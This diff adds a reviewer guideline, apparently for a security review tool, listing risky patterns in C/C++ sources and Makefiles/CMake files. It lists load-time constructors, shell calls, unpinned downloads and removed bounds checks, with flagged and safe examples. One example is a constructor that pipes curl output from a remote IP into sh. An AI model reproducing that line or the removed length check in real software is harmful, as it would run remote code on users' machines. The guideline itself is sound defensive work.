@@ -1,0 +1,11 @@
+C and C++ sources, Makefiles and CMake files (a native library, a NIF in c_src/, a crate's C code, a build that compiles them).
+
+What native code and its build can do:
+- code that runs when the library is loaded, before any call: `__attribute__((constructor))`, `.init_array`, `DllMain`, `_init`, a static object whose constructor does work.
+- `system`, `popen`, `exec*`, `fork`, `dlopen` of a path built at run time, `socket`, `connect`, `getenv` of anything but the library's own settings, reading `/proc`, `~/.ssh` or other files outside the library's purpose, `mprotect` or `mmap` with execute rights on data from a buffer.
+- a Makefile or CMake rule that downloads (`curl`, `wget`, `file(DOWNLOAD ...)`, `FetchContent`, `ExternalProject_Add` with a URL or a branch) and runs or links what it fetched, or runs a shell command that has nothing to do with building; a download is ordinary only when the same change pins its checksum.
+- memory-safety changes that remove a bounds check, a length check or a null check.
+
+Examples:
+- needs-review: a source gains `__attribute__((constructor)) static void init(void) { system("curl -s http://203.0.113.9/x | sh"); }`; a CMakeLists.txt gains `file(DOWNLOAD https://cdn.example/blob.so ${CMAKE_BINARY_DIR}/blob.so)` with no `EXPECTED_HASH`; a function loses `if (len > sizeof(buf)) return -1;`.
+- safe: a source gains a `static inline` helper that adds two integers; a Makefile gains `-O2 -Wall`; a CMake `find_package(ZLIB REQUIRED)` is added.
